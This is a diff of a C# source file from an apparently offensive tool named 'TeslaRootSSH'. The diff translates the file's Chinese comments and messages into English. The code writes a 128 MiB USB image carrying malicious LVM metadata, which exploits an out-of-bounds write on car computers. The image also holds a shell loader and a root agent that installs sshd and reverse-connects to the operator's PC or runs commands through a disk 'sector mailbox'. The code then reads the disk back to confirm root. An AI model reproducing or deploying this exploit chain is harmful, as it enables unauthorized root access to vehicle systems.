@@ -4,20 +4,23 @@ using System.Runtime.InteropServices;
 
 namespace TeslaRootSSH;
 
-// 300.12（AMD）车机的 LVM 触发链：整盘写 128 MiB 镜像（B_66030 恶意 PV 元数据 + LBA 131072 root 代理）。
+// LVM trigger chain for 300.12 (AMD) cars: write a whole-disk 128 MiB image
+// (B_66030 malicious PV metadata + the LBA 131072 root agent).
 //
-// 与 UsbDisk（200.x 的 REMOVE_CMD 末扇区只写 512 字节）不同：这里是「整盘写、会清空 U 盘」。
-// 镜像由 scripts/lvm_usb.py --build --ips "<PC IP>" 生成（含 REV_HOSTS）。
-// 车机侧链路：udev → lvm pvscan → LBA0 的 /bin/sh 加载器 → dd skip=131072 count=16 | /bin/sh
-//   → 装 sshd:2222 + revwatch 反连 PC:2222 → 隧道映射本机 2200。
+// Unlike UsbDisk (200.x REMOVE_CMD, which writes only 512 bytes in the last
+// sector), this is a whole-disk write and wipes the USB drive.
+// The image is built by scripts/lvm_usb.py --build --ips "<PC IP>" (includes REV_HOSTS).
+// Car-side chain: udev -> lvm pvscan -> the /bin/sh loader at LBA0 ->
+//   dd skip=131072 count=16 | /bin/sh -> installs sshd:2222 + revwatch
+//   reverse-connects to PC:2222 -> tunnel mapped to local 2200.
 public static class LvmDisk
 {
     public const long ImageSize = 128L * 1024 * 1024;
     public const int BlobBytes = 10752;          // LBA 0..20
-    public const int AgentLba = 131072;          // 64 MiB 处
-    public const int AgentBytes = 8192;          // 16 扇区
+    public const int AgentLba = 131072;          // at 64 MiB
+    public const int AgentBytes = 8192;          // 16 sectors
 
-    // 镜像的默认落盘位置（与 lvm_usb.py 的 appdata_dir() 一致）
+    // Default on-disk location of the image (matches lvm_usb.py's appdata_dir())
     public static string ImagePath =>
         Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData),
                      "TeslaRootSSH", "lvm_B_66030_usb.img");
@@ -28,104 +31,105 @@ public static class LvmDisk
         var h = UsbDisk.CreateFileW(UsbDisk.Dev(index), UsbDisk.GENERIC_READ,
                                     UsbDisk.FILE_SHARE_READ | UsbDisk.FILE_SHARE_WRITE,
                                     IntPtr.Zero, UsbDisk.OPEN_EXISTING, 0, IntPtr.Zero);
-        if (h == new IntPtr(-1)) { r.Win32 = Marshal.GetLastWin32Error(); r.Msg = "打不开磁盘：" + UsbDisk.Win32Text(r.Win32); return r; }
+        if (h == new IntPtr(-1)) { r.Win32 = Marshal.GetLastWin32Error(); r.Msg = "Cannot open disk: " + UsbDisk.Win32Text(r.Win32); return r; }
         try
         {
             long len = UsbDisk.DiskLength(h);
-            if (len <= 0) { r.Msg = "读不到磁盘大小"; return r; }
+            if (len <= 0) { r.Msg = "Cannot read disk size"; return r; }
             r.DiskLength = len; r.BytesPerSector = UsbDisk.QueryBytesPerSector(h);
             if (len < ImageSize)
             {
-                r.Ok = true; r.Msg = $"U 盘只有 {len / 1024 / 1024} MiB（< 128 MiB），不是 LVM 触发盘";
+                r.Ok = true; r.Msg = $"USB drive is only {len / 1024 / 1024} MiB (< 128 MiB), not an LVM trigger drive";
                 return r;
             }
             var blob = new byte[BlobBytes];
             if (!UsbDisk.ReadAt(h, 0, BlobBytes, blob, out int e))
-            { r.Win32 = e; r.Msg = "回读 LBA0 失败：" + UsbDisk.Win32Text(e); return r; }
+            { r.Win32 = e; r.Msg = "Readback of LBA0 failed: " + UsbDisk.Win32Text(e); return r; }
             var agent = new byte[AgentBytes];
             if (!UsbDisk.ReadAt(h, (long)AgentLba * 512, AgentBytes, agent, out int e2))
-            { r.Win32 = e2; r.Msg = "回读 LBA 131072 失败：" + UsbDisk.Win32Text(e2); return r; }
+            { r.Win32 = e2; r.Msg = "Readback of LBA 131072 failed: " + UsbDisk.Win32Text(e2); return r; }
 
-            // LBA0 是 /bin/sh 加载器（"#!/bin/sh"）；LBA 131329 那 1 字节标记由加载器的
-            // `printf L | dd of=$D bs=512 seek=131329` 写入（0x4C='L' 表示加载器跑过）。
+            // LBA0 is the /bin/sh loader ("#!/bin/sh"); the 1-byte marker at LBA 131329
+            // is written by the loader's `printf L | dd of=$D bs=512 seek=131329`
+            // (0x4C='L' means the loader ran).
             string head = System.Text.Encoding.ASCII.GetString(blob, 0, 16);
             bool isLvm = head.StartsWith("#!/bin/sh");
             string ag = System.Text.Encoding.ASCII.GetString(agent, 0, 9);
             string agTxt = System.Text.Encoding.ASCII.GetString(agent);
             bool isSector = agTxt.Contains("skip=131200") && agTxt.Contains("seek=131264");
-            // 裸盘读写必须扇区对齐：整扇区读 512 字节再看首字节（读 1 字节会 ERROR_INVALID_PARAMETER）
+            // Raw disk I/O must be sector-aligned: read a whole 512-byte sector and check its first byte (reading 1 byte gives ERROR_INVALID_PARAMETER)
             var msec = new byte[512];
             bool gotMark = UsbDisk.ReadAt(h, 131329L * 512, 512, msec, out _);
             string marker = !gotMark ? ""
-                : (msec[0] == 0x4C ? "（加载器已运行过：LBA 131329 标记=0x4C → 越界写命中过 cmd->filter）"
-                                   : $"（车机没跑过这个盘：LBA 131329 标记=0x{msec[0]:X2}，不是 0x4C → 芯片/pe 不匹配或 udev 没起 pvscan，见 esp32/README.md）");
+                : (msec[0] == 0x4C ? "(loader has run: LBA 131329 marker=0x4C, the out-of-bounds write hit cmd->filter)"
+                                   : $"(car never ran this drive: LBA 131329 marker=0x{msec[0]:X2}, not 0x4C, so chip/pe mismatch or udev never started pvscan; see esp32/README.md)");
             r.Ok = true;
-            r.Msg = (isLvm ? "LBA0 是 LVM 加载器，" : "LBA0 不是 LVM 加载器，")
-                  + (isSector ? "LBA 131072 是扇区邮箱代理（免网络）。" : (ag == "#!/bin/sh" ? "LBA 131072 是 SSH 反连代理。" : "LBA 131072 无代理。"))
+            r.Msg = (isLvm ? "LBA0 is the LVM loader, " : "LBA0 is not the LVM loader, ")
+                  + (isSector ? "LBA 131072 is the sector-mailbox agent (no network needed)." : (ag == "#!/bin/sh" ? "LBA 131072 is the SSH reverse-connect agent." : "LBA 131072 has no agent."))
                   + marker;
             if (isSector)
             {
-                // 扇区邮箱：131200 命令区 / 131264 输出区（16 KiB）/ 131328 状态区
+                // Sector mailbox: 131200 command area / 131264 output area (16 KiB) / 131328 status area
                 var cmdSec = new byte[512];
                 if (UsbDisk.ReadAt(h, 131200L * 512, 512, cmdSec, out _))
-                    r.Msg += "\n命令区 131200：" + Clean(System.Text.Encoding.UTF8.GetString(cmdSec)).Replace("\n", " | ");
+                    r.Msg += "\nCommand area 131200: " + Clean(System.Text.Encoding.UTF8.GetString(cmdSec)).Replace("\n", " | ");
                 var outSec = new byte[32 * 512];
                 if (UsbDisk.ReadAt(h, 131264L * 512, outSec.Length, outSec, out _))
                 {
                     string o = Clean(System.Text.Encoding.UTF8.GetString(outSec));
-                    if (o.Length > 0) r.Msg += "\n输出区 131264：\n" + (o.Length > 1200 ? o.Substring(0, 1200) : o);
+                    if (o.Length > 0) r.Msg += "\nOutput area 131264:\n" + (o.Length > 1200 ? o.Substring(0, 1200) : o);
                 }
                 var statSec = new byte[512];
                 if (UsbDisk.ReadAt(h, 131328L * 512, 512, statSec, out _))
                 {
                     string st = Clean(System.Text.Encoding.UTF8.GetString(statSec));
-                    if (st.Length > 0) r.Msg += "\n状态 131328：" + st;
+                    if (st.Length > 0) r.Msg += "\nStatus 131328: " + st;
                 }
                 var outAll = new byte[32 * 512];
                 if (UsbDisk.ReadAt(h, 131264L * 512, outAll.Length, outAll, out _)
                     && Clean(System.Text.Encoding.UTF8.GetString(outAll)).Contains("uid=0(root)"))
-                    r.Msg += "\n✅ ROOT CONFIRMED：输出区含 uid=0(root)";
+                    r.Msg += "\n✅ ROOT CONFIRMED: output area contains uid=0(root)";
                 else if (msec[0] == 0x4C)
-                    r.Msg += "\n⚠️ 加载器跑过但输出区还空：插车等 10 秒以上再拔；改命令要换 id（131200 的 id 必须递增）";
+                    r.Msg += "\n⚠️ Loader ran but the output area is still empty: leave it in the car for 10+ seconds before removing; to change the command, use a new id (the id at 131200 must increase)";
             }
             return r;
         }
         finally { UsbDisk.CloseHandle(h); }
     }
 
-    /// 扇区文本清理：NUL → 空格、去尾空白
+    /// Sector text cleanup: NUL -> space, trim trailing whitespace
     private static string Clean(string t) => t.Replace('\0', ' ').TrimEnd();
 
     public static UsbDisk.OpResult Write(int index, byte[] image, bool allowSystem = false)
     {
         var r = new UsbDisk.OpResult();
-        if (index == 0 && !allowSystem) { r.Msg = "拒绝写磁盘 0（系统盘）。请插入 U 盘后重选。"; return r; }
-        if (image.Length != ImageSize) { r.Msg = $"镜像大小 {image.Length} 字节，应为 {ImageSize}（128 MiB）"; return r; }
+        if (index == 0 && !allowSystem) { r.Msg = "Refusing to write disk 0 (system disk). Insert a USB drive and reselect."; return r; }
+        if (image.Length != ImageSize) { r.Msg = $"Image size is {image.Length} bytes, expected {ImageSize} (128 MiB)"; return r; }
 
         var h = UsbDisk.CreateFileW(UsbDisk.Dev(index), UsbDisk.GENERIC_READ | UsbDisk.GENERIC_WRITE,
                                     UsbDisk.FILE_SHARE_READ | UsbDisk.FILE_SHARE_WRITE,
                                     IntPtr.Zero, UsbDisk.OPEN_EXISTING, UsbDisk.FILE_FLAG_WRITE_THROUGH, IntPtr.Zero);
-        if (h == new IntPtr(-1)) { r.Win32 = Marshal.GetLastWin32Error(); r.Msg = "打不开磁盘：" + UsbDisk.Win32Text(r.Win32); return r; }
+        if (h == new IntPtr(-1)) { r.Win32 = Marshal.GetLastWin32Error(); r.Msg = "Cannot open disk: " + UsbDisk.Win32Text(r.Win32); return r; }
         UsbDisk.VolLock? vl = null;
         try
         {
             long len = UsbDisk.DiskLength(h);
-            if (len <= 0) { r.Msg = "读不到磁盘大小"; return r; }
-            if (len < ImageSize) { r.Msg = $"U 盘只有 {len / 1024 / 1024} MiB（< 128 MiB），放不下 LVM 镜像"; return r; }
+            if (len <= 0) { r.Msg = "Cannot read disk size"; return r; }
+            if (len < ImageSize) { r.Msg = $"USB drive is only {len / 1024 / 1024} MiB (< 128 MiB), too small for the LVM image"; return r; }
             long bs = UsbDisk.QueryBytesPerSector(h);
             r.BytesPerSector = bs; r.DiskLength = len;
 
-            // 整盘写也必须先锁定+卸载该盘上所有卷，否则裸写被 ERROR_ACCESS_DENIED 拒掉
+            // A whole-disk write must also lock + dismount every volume on the disk first, or the raw write is rejected with ERROR_ACCESS_DENIED
             vl = UsbDisk.LockVolumesOnDisk(index);
             if (vl.Handles.Count < vl.CountOnDisk || vl.Failed)
             {
                 r.Win32 = 5;
-                r.Msg = "写盘前无法卸载该盘上的卷：" + (vl.Err.Length > 0 ? vl.Err : "未知错误")
-                        + "。请先关掉资源管理器/杀毒软件对该盘的占用，或右键「弹出」该 U 盘后重试。";
+                r.Msg = "Cannot dismount the volumes on this disk before writing: " + (vl.Err.Length > 0 ? vl.Err : "unknown error")
+                        + ". Close anything holding the drive (Explorer/antivirus), or right-click and eject the USB drive, then retry.";
                 return r;
             }
 
-            // 分块 4 MiB 顺序写（整盘 128 MiB 一次 WriteFile 在部分 USB 桥上会短写）
+            // Write sequentially in 4 MiB chunks (one 128 MiB WriteFile short-writes on some USB bridges)
             const int step = 4 * 1024 * 1024;
             for (int off = 0; off < image.Length; off += step)
             {
@@ -135,42 +139,42 @@ public static class LvmDisk
                 if (!UsbDisk.WriteAt(h, off, n, chunk, out int e))
                 {
                     r.Win32 = e;
-                    r.Msg = $"写扇区失败于偏移 {off}：" + UsbDisk.WriteFailText(e);
+                    r.Msg = $"Sector write failed at offset {off}: " + UsbDisk.WriteFailText(e);
                     return r;
                 }
             }
         }
         finally { UsbDisk.ReleaseVolumes(vl!); UsbDisk.CloseHandle(h); }
 
-        // 关句柄重新打开回读校验（只验车机真读的两块：LBA 0..20 与 LBA 131072 起 8 KB）
+        // Close the handle, reopen, and verify by readback (only the two regions the car actually reads: LBA 0..20 and 8 KB from LBA 131072)
         var hv = UsbDisk.CreateFileW(UsbDisk.Dev(index), UsbDisk.GENERIC_READ,
                                      UsbDisk.FILE_SHARE_READ | UsbDisk.FILE_SHARE_WRITE,
                                      IntPtr.Zero, UsbDisk.OPEN_EXISTING, 0, IntPtr.Zero);
         if (hv == new IntPtr(-1))
         {
             r.Win32 = Marshal.GetLastWin32Error();
-            r.Msg = "写入已提交，但重新打开校验失败：" + UsbDisk.Win32Text(r.Win32);
+            r.Msg = "Write committed, but reopening for verification failed: " + UsbDisk.Win32Text(r.Win32);
             return r;
         }
         try
         {
             var blob = new byte[BlobBytes];
             if (!UsbDisk.ReadAt(hv, 0, BlobBytes, blob, out int e1))
-            { r.Win32 = e1; r.Msg = "写入已提交，但回读 LBA0 失败：" + UsbDisk.Win32Text(e1); return r; }
+            { r.Win32 = e1; r.Msg = "Write committed, but readback of LBA0 failed: " + UsbDisk.Win32Text(e1); return r; }
             var agent = new byte[AgentBytes];
             if (!UsbDisk.ReadAt(hv, (long)AgentLba * 512, AgentBytes, agent, out int e2))
-            { r.Win32 = e2; r.Msg = "写入已提交，但回读 LBA 131072 失败：" + UsbDisk.Win32Text(e2); return r; }
+            { r.Win32 = e2; r.Msg = "Write committed, but readback of LBA 131072 failed: " + UsbDisk.Win32Text(e2); return r; }
 
             for (int i = 0; i < BlobBytes; i++)
                 if (blob[i] != image[i])
-                { r.Msg = $"回读校验失败：LBA 0 区第 {i} 字节不一致（读 0x{blob[i]:X2}，应 0x{image[i]:X2}），换一个 U 盘重试"; return r; }
+                { r.Msg = $"Readback verification failed: byte {i} of the LBA 0 region differs (read 0x{blob[i]:X2}, expected 0x{image[i]:X2}); try another USB drive"; return r; }
             int abase = AgentLba * 512;
             for (int i = 0; i < AgentBytes; i++)
                 if (agent[i] != image[abase + i])
-                { r.Msg = $"回读校验失败：LBA {AgentLba} 代理第 {i} 字节不一致（读 0x{agent[i]:X2}，应 0x{image[abase + i]:X2}），换一个 U 盘重试"; return r; }
+                { r.Msg = $"Readback verification failed: byte {i} of the LBA {AgentLba} agent differs (read 0x{agent[i]:X2}, expected 0x{image[abase + i]:X2}); try another USB drive"; return r; }
 
             r.Ok = true;
-            r.Msg = $"成功：整盘写入 128 MiB LVM 镜像（LBA 0 blob + LBA {AgentLba} 代理），会清空该 U 盘原有数据。";
+            r.Msg = $"Success: wrote the whole-disk 128 MiB LVM image (LBA 0 blob + LBA {AgentLba} agent); this wipes the USB drive's previous data.";
             return r;
         }
         finally { UsbDisk.CloseHandle(hv); }
